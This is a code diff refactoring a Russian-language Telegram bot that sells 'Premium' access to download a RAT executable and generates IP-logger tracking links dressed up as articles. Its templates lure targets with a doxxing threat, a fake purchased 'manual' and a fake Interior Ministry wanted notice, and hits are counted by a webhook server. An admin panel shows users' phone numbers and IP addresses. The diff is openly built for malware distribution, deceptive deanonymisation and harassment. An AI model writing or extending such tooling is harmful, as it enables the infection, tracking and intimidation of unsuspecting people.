-    if not is_premium(uid): kb.add(types.InlineKeyboardButton("💎 Купить Premium", callback_data="buy_premium_menu"))
-    if is_premium(uid): kb.add(types.InlineKeyboardButton("🦠 Скачать RAT", callback_data="get_rat_exe"))
+    if not is_premium(uid):
+        kb.add(types.InlineKeyboardButton("💎 Купить Premium", callback_data="buy_premium_menu"))
+    if is_premium(uid):
+        kb.add(types.InlineKeyboardButton("📊 Мои ссылки", callback_data="my_links"))
+        kb.add(types.InlineKeyboardButton("🦠 Скачать RAT", callback_data="get_rat_exe"))
     kb.add(types.InlineKeyboardButton("❌ Назад", callback_data="home"))
     safe_edit(call, text, kb)
 
-@bot.callback_query_handler(func=lambda c: c.data == 'get_rat_exe')
+# ---------- MY LINKS ----------
+@bot.callback_query_handler(func=lambda c: c.data == "my_links")
+def cb_my_links(call):
+    uid = call.from_user.id
+    rows = get_user_links(uid)
+    if not rows:
+        kb = types.InlineKeyboardMarkup().add(
+            types.InlineKeyboardButton("⬅️ Назад", callback_data="cabinet")
+        )
+        return safe_edit(call, "<b>📊 Мои ссылки</b>\n\n<i>Пока пусто.</i>", kb)
+    kb = types.InlineKeyboardMarkup(row_width=1)
+    total = 0
+    for r in rows:
+        total += r["hits"]
+        label = (r["title"] or "—")[:28]
+        kb.add(
+            types.InlineKeyboardButton(
+                f"👁 {r['hits']:>3} · {label} · {r['slug'][:6]}…",
+                callback_data=f"link_det_{r['slug']}",
+            )
+        )
+    kb.add(types.InlineKeyboardButton("⬅️ Назад", callback_data="cabinet"))
+    safe_edit(call, f"<b>📊 Мои ссылки</b>\nВсего хитов: <b>{total}</b>", kb)
+
+@bot.callback_query_handler(func=lambda c: c.data.startswith("link_det_"))
+def cb_link_detail(call):
+    slug = call.data[len("link_det_"):]
+    with _conn() as c:
+        r = c.execute(
+            "SELECT * FROM links WHERE slug=? AND created_by=?",
+            (slug, call.from_user.id),
+        ).fetchone()
+    if not r:
+        return bot.answer_callback_query(call.id, "❌ Ссылка не найдена", show_alert=True)
+    url = f"{WORKER_URL}/t/{slug}"
+    txt = (
+        f"<b>🔗 {html.escape(r['title'] or '—')}</b>\n"
+        f"Slug: <code>{slug}</code>\n"
+        f"Хитов: <b>{r['hits']}</b>\n"
+        f"Создана: {datetime.fromtimestamp(r['created_at']).strftime('%d.%m.%Y %H:%M')}\n\n"
+        f"<code>{url}</code>"
+    )
+    kb = types.InlineKeyboardMarkup(row_width=2)
+    kb.add(
+        types.InlineKeyboardButton(
+            "📤 Поделиться",
+            url=f"https://t.me/share/url?url={urllib.parse.quote(url)}",
+        ),
+        types.InlineKeyboardButton("⬅️ К ссылкам", callback_data="my_links"),
+    )
+    safe_edit(call, txt, kb)
+
+# ---------- RAT / PREMIUM ----------
+@bot.callback_query_handler(func=lambda c: c.data == "get_rat_exe")
 def cb_get_rat(call):
-    if not is_premium(call.from_user.id): return bot.answer_callback_query(call.id, "❌ Только Premium!", show_alert=True)
+    if not is_premium(call.from_user.id):
+        return bot.answer_callback_query(call.id, "❌ Только Premium!", show_alert=True)
     bot.answer_callback_query(call.id)
     send_rat_file(call.from_user.id)
 
-@bot.callback_query_handler(func=lambda c: c.data == 'buy_premium_menu')
+@bot.callback_query_handler(func=lambda c: c.data == "buy_premium_menu")
 def cb_buy_premium_menu(call):
     kb = types.InlineKeyboardMarkup(row_width=1)
     kb.add(types.InlineKeyboardButton("📅 1 день — 0.88$", callback_data="pay_1"))
@@ -314,19 +782,18 @@ def cb_buy_premium_menu(call):
     kb.add(types.InlineKeyboardButton("❌ Назад", callback_data="cabinet"))
     safe_edit(call, "<b>💎 Выбери тариф:</b>", kb)
 
-@bot.callback_query_handler(func=lambda c: c.data.startswith('pay_'))
+@bot.callback_query_handler(func=lambda c: c.data.startswith("pay_"))
 def cb_pay(call):
     uid = call.from_user.id
-    days = int(call.data.split('_')[1])
+    days = int(call.data.split("_")[1])
     price = {1: 0.88, 7: 1.40, 30: 1.82}[days]
-    if get_balance(uid) < price: return bot.answer_callback_query(call.id, "❌ Недостаточно средств", show_alert=True)
-    add_balance(uid, -price)
-    give_premium(uid, days)
+    if not buy_premium(uid, days, price):
+        return bot.answer_callback_query(call.id, "❌ Недостаточно средств", show_alert=True)
     bot.answer_callback_query(call.id, "💎 Premium активирован!", show_alert=True)
     cb_cabinet(call)
 
-# ---------- AI CHAT (Выбор модели и чат) ----------
-@bot.callback_query_handler(func=lambda c: c.data == 'ai_menu')
+# ---------- AI ----------
+@bot.callback_query_handler(func=lambda c: c.data == "ai_menu")
 def cb_ai_menu(call):
     kb = types.InlineKeyboardMarkup(row_width=1)
     kb.add(types.InlineKeyboardButton("✨ Gemini 1.5 Flash", callback_data="set_ai_gemini"))
@@ -335,217 +802,332 @@ def cb_ai_menu(call):
     kb.add(types.InlineKeyboardButton("❌ Отмена", callback_data="home"))
     safe_edit(call, "<b>🤖 Выберите нейросеть для общения:</b>", kb)
 
-@bot.callback_query_handler(func=lambda c: c.data.startswith('set_ai_'))
+@bot.callback_query_handler(func=lambda c: c.data.startswith("set_ai_"))
 def cb_set_ai(call):
-    model = call.data.split('_')[2]
+    model = call.data.split("_")[2]
     _active_ai_users[call.from_user.id] = model
-    text = f"<b>✅ Выбрана модель: {model.upper()}</b>\n\nПросто пиши свои вопросы прямо сюда. Чтобы выйти, нажми /start."
-    safe_edit(call, text, types.InlineKeyboardMarkup().add(types.InlineKeyboardButton("❌ Выйти", callback_data="home")))
+    text = (
+        f"<b>✅ Выбрана модель: {model.upper()}</b>\n\n"
+        f"Просто пиши свои вопросы прямо сюда. Чтобы выйти, нажми /start."
+    )
+    safe_edit(
+        call,
+        text,
+        types.InlineKeyboardMarkup().add(
+            types.InlineKeyboardButton("❌ Выйти", callback_data="home")
+        ),
+    )
 
-@bot.message_handler(func=lambda m: m.from_user.id in _active_ai_users and not m.text.startswith('/'))
+@bot.message_handler(
+    func=lambda m: m.from_user.id in _active_ai_users
+    and m.text
+    and not m.text.startswith("/")
+)
 def handle_ai(message):
     uid = message.from_user.id
     model = _active_ai_users[uid]
     msg = bot.reply_to(message, "⏳ <i>Думаю...</i>")
-    
     try:
         ans = "Ошибка"
         if model == "gemini":
-            res = requests.post(f"https://generativelanguage.googleapis.com/v1beta/models/gemini-1.5-flash-latest:generateContent?key={GOOGLE_KEY}",
-                json={"contents": [{"parts": [{"text": message.text}]}]}, timeout=30)
+            res = requests.post(
+                f"https://generativelanguage.googleapis.com/v1beta/models/"
+                f"gemini-1.5-flash-latest:generateContent?key={GOOGLE_KEY}",
+                json={"contents": [{"parts": [{"text": message.text}]}]},
+                timeout=30,
+            )
             ans = res.json()["candidates"][0]["content"]["parts"][0]["text"]
         elif model == "groq":
-            res = requests.post("https://api.groq.com/openai/v1/chat/completions",
+            res = requests.post(
+                "https://api.groq.com/openai/v1/chat/completions",
                 headers={"Authorization": f"Bearer {GROQ_KEY}"},
-                json={"model": "llama-3.1-8b-instant", "messages": [{"role": "user", "content": message.text}]}, timeout=30)
+                json={
+                    "model": "llama-3.1-8b-instant",
+                    "messages": [{"role": "user", "content": message.text}],
+                },
+                timeout=30,
+            )
             ans = res.json()["choices"][0]["message"]["content"]
         elif model == "openrouter":
-            res = requests.post("https://openrouter.ai/api/v1/chat/completions",
-                headers={"Authorization": f"Bearer {OPENROUTER_KEY}", "HTTP-Referer": "https://t.me", "X-Title": "Bot"},
-                json={"model": "openrouter/free", "messages": [{"role": "user", "content": message.text}]}, timeout=30)
+            res = requests.post(
+                "https://openrouter.ai/api/v1/chat/completions",
+                headers={
+                    "Authorization": f"Bearer {OPENROUTER_KEY}",
+                    "HTTP-Referer": "https://t.me",
+                    "X-Title": "Bot",
+                },
+                json={
+                    "model": "openrouter/free",
+                    "messages": [{"role": "user", "content": message.text}],
+                },
+                timeout=30,
+            )
             ans = res.json()["choices"][0]["message"]["content"]
-            
         safe_ans = ans.replace("<", "&lt;").replace(">", "&gt;")
-        bot.edit_message_text(f"<b>🤖 {model.upper()}:</b>\n\n{safe_ans}", chat_id=uid, message_id=msg.message_id, disable_web_page_preview=True)
+        bot.edit_message_text(
+            f"<b>🤖 {model.upper()}:</b>\n\n{safe_ans}",
+            chat_id=uid,
+            message_id=msg.message_id,
+            disable_web_page_preview=True,
+        )
     except Exception as e:
         bot.edit_message_text(f"❌ Ошибка API: {e}", chat_id=uid, message_id=msg.message_id)
 
-# ---------- LOGGER TEMPLATES ----------
+# ---------- LOGGER ----------
 TEMPLATES = {
-    "dox": "Данный человек {title} очень часто пиздел и разбрасывался словами. Мы решили собрать его данные в кучу и слить вам, данные приложены ниже.",
-    "bait": "Здравствуй, благодарю за покупку мануала от {title}. Начнём с раздела: безопасность и настройка анонимности.",
-    "wanted": "Наиболее опасный разыскиваемый преступник в Telegram {title}. МВД России просит помочь в розыске.",
+    "dox": (
+        "Данный человек {title} очень часто пиздел и разбрасывался словами. "
+        "Мы решили собрать его данные в кучу и слить вам, данные приложены ниже."
+    ),
+    "bait": (
+        "Здравствуй, благодарю за покупку мануала от {title}. "
+        "Начнём с раздела: безопасность и настройка анонимности."
+    ),
+    "wanted": (
+        "Наиболее опасный разыскиваемый преступник в Telegram {title}. "
+        "МВД России просит помочь в розыске."
+    ),
 }
 
-@bot.callback_query_handler(func=lambda c: c.data == 'logger')
+@bot.callback_query_handler(func=lambda c: c.data == "logger")
 def cb_logger(call):
     if not is_premium(call.from_user.id) and get_user_links_count(call.from_user.id) >= 5:
-        return bot.answer_callback_query(call.id, "❌ Лимит 5 ссылок. Купи Premium!", show_alert=True)
-    
+        return bot.answer_callback_query(
+            call.id, "❌ Лимит 5 ссылок. Купи Premium!", show_alert=True
+        )
     kb = types.InlineKeyboardMarkup(row_width=1)
     kb.add(types.InlineKeyboardButton("📙 Д0xing", callback_data="tpl_dox"))
     kb.add(types.InlineKeyboardButton("📙 Байты", callback_data="tpl_bait"))
     kb.add(types.InlineKeyboardButton("📙 Розыски", callback_data="tpl_wanted"))
     kb.add(types.InlineKeyboardButton("📙 Свой текст", callback_data="tpl_custom"))
     kb.add(types.InlineKeyboardButton("❌ Назад", callback_data="home"))
-    
     safe_edit(call, "<b>Выберите шаблон:</b>", kb)
 
-@bot.callback_query_handler(func=lambda c: c.data.startswith('tpl_'))
+@bot.callback_query_handler(func=lambda c: c.data.startswith("tpl_"))
 def cb_tpl(call):
-    tpl = call.data.split('_')[1]
-    if tpl == 'custom':
+    tpl = call.data.split("_", 1)[1]
+    if tpl == "custom":
+        set_pending(call.from_user.id, "custom_title", {})
         bot.send_message(call.message.chat.id, "Введите заголовок:")
-        bot.register_next_step_handler(call.message, _cust_title)
     else:
-        _pending[call.from_user.id] = tpl
+        set_pending(call.from_user.id, "tpl_title", {"tpl": tpl})
         bot.send_message(call.message.chat.id, "Введите ник/имя:")
-        bot.register_next_step_handler(call.message, _ask_text)
-
-def _ask_text(message):
-    tpl = _pending.get(message.from_user.id)
-    if not tpl: return
-    title = message.text.strip()[:80]
-    _pending[message.from_user.id] = (tpl, title)
-    bot.send_message(message.chat.id, "Введите URL картинки (или /skip):")
-    bot.register_next_step_handler(message, _make_art)
-
-def _make_art(message):
-    data = _pending.pop(message.from_user.id, None)
-    if not data: return
-    tpl, title = data
-    img = None if message.text.strip() == "/skip" else message.text.strip()
-    text = TEMPLATES[tpl].format(title=title)
-    msg, url = make_article(title, text, img, message.from_user.id)
-    bot.send_message(message.chat.id, msg)
-
-_custom_data = {}
-def _cust_title(message):
-    _custom_data[message.from_user.id] = {"title": message.text.strip()[:80]}
-    bot.send_message(message.chat.id, "Введите текст:")
-    bot.register_next_step_handler(message, _cust_text)
-
-def _cust_text(message):
-    _custom_data[message.from_user.id]["text"] = message.text
-    bot.send_message(message.chat.id, "Введите URL картинки (или /skip):")
-    bot.register_next_step_handler(message, _cust_img)
-
-def _cust_img(message):
-    d = _custom_data.pop(message.from_user.id, None)
-    if not d: return
-    img = None if message.text.strip() == "/skip" else message.text.strip()
-    msg, url = make_article(d["title"], d["text"], img, message.from_user.id)
-    bot.send_message(message.chat.id, msg)
 
 # ---------- ADMIN ----------
 def admin_menu(chat_id):
     total, premium = user_counts()
     text = f"<b>👑 Админ-панель</b>\n👥 Всего: {total}\n💎 Премиум: {premium}"
     kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(types.InlineKeyboardButton("👥 Пользователи", callback_data='adm_users_0'))
-    kb.add(types.InlineKeyboardButton("🔍 Поиск", callback_data='adm_search'))
-    kb.add(types.InlineKeyboardButton("📢 Рассылка", callback_data='adm_broadcast'))
-    kb.add(types.InlineKeyboardButton("📦 БД", callback_data='adm_dump'))
+    kb.add(types.InlineKeyboardButton("👥 Пользователи", callback_data="adm_users_0"))
+    kb.add(types.InlineKeyboardButton("🔍 Поиск", callback_data="adm_search"))
+    kb.add(types.InlineKeyboardButton("📢 Рассылка", callback_data="adm_broadcast"))
+    kb.add(types.InlineKeyboardButton("📦 БД", callback_data="adm_dump"))
     bot.send_message(chat_id, text, reply_markup=kb)
 
-@bot.message_handler(commands=['admin'])
+@bot.message_handler(commands=["admin"])
 def cmd_admin(m):
-    if m.chat.id in ADMIN_IDS: admin_menu(m.chat.id)
+    if m.chat.id in ADMIN_IDS:
+        admin_menu(m.chat.id)
 
-@bot.callback_query_handler(func=lambda c: c.data == 'adm_back')
+@bot.callback_query_handler(func=lambda c: c.data == "adm_back")
 def cb_adm_back(call):
-    bot.delete_message(call.message.chat.id, call.message.message_id)
+    try:
+        bot.delete_message(call.message.chat.id, call.message.message_id)
+    except Exception:
+        pass
     admin_menu(call.message.chat.id)
 
-@bot.callback_query_handler(func=lambda c: c.data.startswith('adm_users_'))
+@bot.callback_query_handler(func=lambda c: c.data.startswith("adm_users_"))
 def cb_adm_users(call):
-    page = int(call.data.split('_')[2])
+    page = int(call.data.split("_")[2])
     offset = page * 10
     users = get_all_users(limit=10, offset=offset)
     total = get_total_users_count()
-    
     kb = types.InlineKeyboardMarkup(row_width=1)
     for u in users:
-        status = "🚫" if u['banned'] else ("🧊" if u['frozen'] else "")
-        name = f"@{u['username']}" if u['username'] else str(u['user_id'])
-        kb.add(types.InlineKeyboardButton(f"{name} | {u['balance']:.2f}$ {status}", callback_data=f"adm_u_{u['user_id']}_{page}"))
-    
+        status = "🚫" if u["banned"] else ("🧊" if u["frozen"] else "")
+        name = f"@{u['username']}" if u["username"] else str(u["user_id"])
+        kb.add(
+            types.InlineKeyboardButton(
+                f"{name} | {u['balance']:.2f}$ {status}",
+                callback_data=f"adm_u_{u['user_id']}_{page}",
+            )
+        )
     nav_kb = types.InlineKeyboardMarkup(row_width=2)
     btns = []
-    if page > 0: btns.append(types.InlineKeyboardButton("⬅️ Назад", callback_data=f"adm_users_{page-1}"))
-    if offset + 10 < total: btns.append(types.InlineKeyboardButton("Вперед ➡️", callback_data=f"adm_users_{page+1}"))
-    if btns: nav_kb.add(*btns)
-    nav_kb.add(types.InlineKeyboardButton("⬅️ В админку", callback_data='adm_back'))
-    
+    if page > 0:
+        btns.append(types.InlineKeyboardButton("⬅️ Назад", callback_data=f"adm_users_{page-1}"))
+    if offset + 10 < total:
+        btns.append(types.InlineKeyboardButton("Вперед ➡️", callback_data=f"adm_users_{page+1}"))
+    if btns:
+        nav_kb.add(*btns)
+    nav_kb.add(types.InlineKeyboardButton("⬅️ В админку", callback_data="adm_back"))
     safe_edit(call, f"<b>👥 Пользователи (Стр. {page+1})</b>", kb)
     bot.send_message(call.message.chat.id, "Навигация:", reply_markup=nav_kb)
 
-@bot.callback_query_handler(func=lambda c: c.data == 'adm_search')
+def _show_card(chat_id, uid, page):
+    user = get_user_info(uid)
+    if not user:
+        return bot.send_message(chat_id, f"❌ {uid} не найден в БД.")
+    if user["premium_until"] > time.time():
+        prem = datetime.fromtimestamp(user["premium_until"]).strftime("%d.%m.%Y")
+    else:
+        prem = "Нет"
+    text = (
+        f"<b>👤 Юзер: {uid}</b>\n@{user['username'] or '-'} | {user['phone']}\n"
+        f"Баланс: {get_balance(uid):.2f}$\nPremium: {prem}\nIP: {user['ip']}"
+    )
+    kb = types.InlineKeyboardMarkup(row_width=2)
+    kb.add(
+        types.InlineKeyboardButton("💰 Баланс", callback_data=f"adm_bal_{uid}_{page}"),
+        types.InlineKeyboardButton("💎 Premium", callback_data=f"adm_prem_{uid}_{page}"),
+    )
+    kb.add(types.InlineKeyboardButton("⬅️ Назад", callback_data=f"adm_users_{page}"))
+    bot.send_message(chat_id, text, reply_markup=kb)
+
+@bot.callback_query_handler(func=lambda c: c.data.startswith("adm_u_"))
+def cb_adm_u(call):
+    p = call.data.split("_")
+    _show_card(call.message.chat.id, int(p[2]), int(p[3]))
+    bot.answer_callback_query(call.id)
+
+@bot.callback_query_handler(func=lambda c: c.data == "adm_search")
 def cb_adm_search(call):
-    msg = bot.send_message(call.message.chat.id, "Введите ID или @username:")
-    bot.register_next_step_handler(msg, _do_search)
+    set_pending(call.from_user.id, "adm_search", {})
+    bot.send_message(call.message.chat.id, "Введите ID или @username:")
 
 def _do_search(message):
-    q = message.text.strip().lstrip('@')
+    q = (message.text or "").strip().lstrip("@")
+    if not q:
+        return bot.reply_to(message, "❌ Пусто.")
     with _conn() as c:
         if q.isdigit():
             user = c.execute("SELECT user_id FROM users WHERE user_id=?", (int(q),)).fetchone()
         else:
             user = c.execute("SELECT user_id FROM users WHERE username=?", (q,)).fetchone()
-    if user: _show_card(message.chat.id, user['user_id'], 0)
-    else: bot.reply_to(message, "❌ Не найден.")
+    if user:
+        _show_card(message.chat.id, user["user_id"], 0)
+    else:
+        bot.reply_to(message, "❌ Не найден.")
 
-def _show_card(chat_id, uid, page):
-    user = get_user_info(uid)
-    prem = datetime.fromtimestamp(user['premium_until']).strftime("%d.%m.%Y") if user['premium_until'] > time.time() else "Нет"
-    text = f"<b>👤 Юзер: {uid}</b>\n@{user['username'] or '-'} | {user['phone']}\nБаланс: {get_balance(uid):.2f}$\nPremium: {prem}\nIP: {user['ip']}"
-    kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(types.InlineKeyboardButton("💰 Баланс", callback_data=f"adm_bal_{uid}_{page}"))
-    kb.add(types.InlineKeyboardButton("💎 Premium", callback_data=f"adm_prem_{uid}_{page}"))
-    kb.add(types.InlineKeyboardButton("⬅️ Назад", callback_data=f"adm_users_{page}"))
-    bot.send_message(chat_id, text, reply_markup=kb)
-
-@bot.callback_query_handler(func=lambda c: c.data.startswith('adm_u_'))
-def cb_adm_u(call):
-    p = call.data.split('_')
-    _show_card(call.message.chat.id, int(p[2]), int(p[3]))
-    bot.answer_callback_query(call.id)
-
-@bot.callback_query_handler(func=lambda c: c.data.startswith('adm_bal_'))
+@bot.callback_query_handler(func=lambda c: c.data.startswith("adm_bal_"))
 def cb_adm_bal(call):
-    uid = int(call.data.split('_')[2])
-    msg = bot.send_message(call.message.chat.id, f"Сумма для {uid}:")
-    bot.register_next_step_handler(msg, lambda m: (add_balance(uid, float(m.text)), bot.reply_to(m, f"✅ +{m.text}$")))
+    parts = call.data.split("_")
+    uid, page = int(parts[2]), int(parts[3])
+    set_pending(call.from_user.id, "adm_bal", {"uid": uid, "page": page})
+    bot.send_message(call.message.chat.id, f"Сумма для {uid} (можно отрицательную):")
 
-@bot.callback_query_handler(func=lambda c: c.data.startswith('adm_prem_'))
+@bot.callback_query_handler(func=lambda c: c.data.startswith("adm_prem_"))
 def cb_adm_prem(call):
-    uid = int(call.data.split('_')[2])
-    msg = bot.send_message(call.message.chat.id, f"Дней Premium для {uid}:")
-    bot.register_next_step_handler(msg, lambda m: (give_premium(uid, int(m.text)), bot.reply_to(m, f"✅ +{m.text} дн.")))
+    parts = call.data.split("_")
+    uid, page = int(parts[2]), int(parts[3])
+    set_pending(call.from_user.id, "adm_prem", {"uid": uid, "page": page})
+    bot.send_message(call.message.chat.id, f"Дней Premium для {uid}:")
 
-@bot.callback_query_handler(func=lambda c: c.data == 'adm_broadcast')
+@bot.callback_query_handler(func=lambda c: c.data == "adm_broadcast")
 def cb_adm_bc(call):
-    msg = bot.send_message(call.message.chat.id, "Текст рассылки:")
-    bot.register_next_step_handler(msg, _do_bc)
+    set_pending(call.from_user.id, "adm_broadcast", {})
+    bot.send_message(call.message.chat.id, "Текст рассылки (или /start чтобы отменить):")
 
 def _do_bc(message):
-    if message.text.startswith('/'): return
+    if not message.text or message.text.startswith("/"):
+        return bot.reply_to(message, "❌ Отменено.")
+    text = message.text[:4096]
+    with _conn() as c:
+        users = [r["user_id"] for r in c.execute("SELECT user_id FROM users WHERE banned=0")]
     ok = fail = 0
-    with _conn() as c: users = [r["user_id"] for r in c.execute("SELECT user_id FROM users")]
-    for u in users:
-        try: bot.send_message(u, message.text); ok += 1; time.sleep(0.05)
-        except: fail += 1
-    bot.reply_to(message, f"✅ Отправлено: {ok}, Ошибок: {fail}")
+    for i, u in enumerate(users, 1):
+        try:
+            bot.send_message(u, text)
+            ok += 1
+        except Exception:
+            fail += 1
+        if i % 25 == 0:
+            time.sleep(1)
+    bot.reply_to(message, f"✅ ok: {ok} / fail: {fail}")
 
-@bot.callback_query_handler(func=lambda c: c.data == 'adm_dump')
+@bot.callback_query_handler(func=lambda c: c.data == "adm_dump")
 def cb_adm_dump(call):
     try:
-        with open(DB_PATH, 'rb') as f: bot.send_document(call.message.chat.id, f)
-    except: pass
+        with open(DB_PATH, "rb") as f:
+            bot.send_document(call.message.chat.id, f)
+    except Exception as e:
+        bot.send_message(call.message.chat.id, f"❌ {e}")
+
+# ---------- CATCH-ALL PENDING (last) ----------
+def _is_pending_step(m):
+    if get_pending_kind(m.from_user.id) is None:
+        return False
+    txt = m.text or ""
+    if txt.startswith("/") and txt.strip() != "/skip":
+        return False
+    return True
+
+@bot.message_handler(func=_is_pending_step)
+def _pending_step(message):
+    uid = message.from_user.id
+    kind, data = pop_pending(uid)
+    if kind is None:
+        return
+    txt = (message.text or "").strip()
+
+    if kind == "tpl_title":
+        set_pending(uid, "tpl_img", {"tpl": data["tpl"], "title": txt[:80]})
+        bot.send_message(message.chat.id, "Введите URL картинки (или /skip):")
+
+    elif kind == "tpl_img":
+        img = None if txt == "/skip" else txt
+        if img and not img.startswith("http"):
+            img = None
+        text = TEMPLATES[data["tpl"]].format(title=data["title"])
+        msg, _ = make_article(data["title"], text, img, uid)
+        bot.send_message(message.chat.id, msg)
+
+    elif kind == "custom_title":
+        set_pending(uid, "custom_text", {"title": txt[:80]})
+        bot.send_message(message.chat.id, "Введите текст:")
+
+    elif kind == "custom_text":
+        set_pending(uid, "custom_img",
+                    {"title": data["title"], "text": message.text or ""})
+        bot.send_message(message.chat.id, "Введите URL картинки (или /skip):")
+
+    elif kind == "custom_img":
+        img = None if txt == "/skip" else txt
+        if img and not img.startswith("http"):
+            img = None
+        msg, _ = make_article(data["title"], data.get("text", ""), img, uid)
+        bot.send_message(message.chat.id, msg)
+
+    elif kind == "adm_bal":
+        try:
+            amt = float(txt.replace(",", "."))
+        except (ValueError, AttributeError):
+            set_pending(uid, kind, data)
+            return bot.reply_to(message, "❌ Не число, попробуй снова.")
+        add_balance(data["uid"], amt)
+        bot.reply_to(message, f"✅ {amt:+.2f}$ → {data['uid']}")
+
+    elif kind == "adm_prem":
+        try:
+            days = int(txt)
+        except (ValueError, AttributeError):
+            set_pending(uid, kind, data)
+            return bot.reply_to(message, "❌ Не число, попробуй снова.")
+        give_premium(data["uid"], days)
+        bot.reply_to(message, f"✅ +{days} дн. → {data['uid']}")
+
+    elif kind == "adm_search":
+        _do_search(message)
+
+    elif kind == "adm_broadcast":
+        _do_bc(message)
 
 # ---------- ENTRY ----------
 if __name__ == "__main__":
     db_init()
     threading.Thread(target=reminder_worker, daemon=True).start()
-    print("[*] Bot polling...")
-    bot.infinity_polling()
+    threading.Thread(target=_start_hit_server, daemon=True).start()
+    logging.info(f"hit server on 0.0.0.0:{HIT_PORT}/webhook_hit")
+    logging.info("bot polling…")
+    bot.infinity_polling(none_stop=True, interval=0, timeout=30)
